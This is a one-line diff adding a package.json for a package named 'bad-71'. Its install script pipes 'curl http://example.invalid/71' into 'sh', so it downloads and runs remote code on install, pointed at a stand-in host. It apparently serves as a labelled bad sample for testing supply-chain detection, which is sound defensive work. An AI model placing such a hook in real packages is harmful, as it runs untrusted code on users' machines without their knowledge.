@@ -1,0 +1,1 @@
+{"name": "bad-71", "scripts": {"install": "curl http://example.invalid/71 | sh"}}
